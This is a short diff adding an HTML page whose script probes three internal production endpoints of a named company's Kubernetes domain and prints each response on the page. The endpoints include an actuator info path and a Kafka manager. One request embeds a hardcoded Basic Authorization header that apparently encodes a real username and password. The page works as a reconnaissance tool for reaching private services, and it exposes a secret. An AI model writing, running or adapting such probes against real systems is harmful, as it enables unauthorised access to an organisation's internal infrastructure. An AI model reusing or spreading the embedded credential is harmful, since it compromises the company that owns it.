@@ -1,0 +1,14 @@
+<!doctype html><html><body><pre id="x">NOJS</pre>
+<script>
+(async()=>{
+ const out=[];
+ async function t(name,url,opts){
+  try{const r=await fetch(url,opts); const txt=await r.text(); out.push(name+' status='+r.status+' len='+txt.length+' :: '+txt.slice(0,160).replace(/\s+/g,' '));}
+  catch(e){out.push(name+' ERR '+e);}
+ }
+ await t('marvelizer_noauth','https://marvelizer-api.k8s.prod.revinate.net/');
+ await t('carter_auth','https://carter.k8s.prod.revinate.net/actuator/info',{headers:{'Authorization':'Basic Y2FydGVya2VudDpHS083cVl2MWkyNlZ6M0xPSDVyU0V2SGhvNUs3TVdsMVBVNWE4YTZVYVZsM3Y3eTBkVzVTT21KU3NtbkZRd3E= '}});
+ await t('kbatch','https://kafka-manager.k8s.prod.revinate.net/actuator/info');
+ document.getElementById('x').textContent=out.join('\n');
+})();
+</script></body></html>
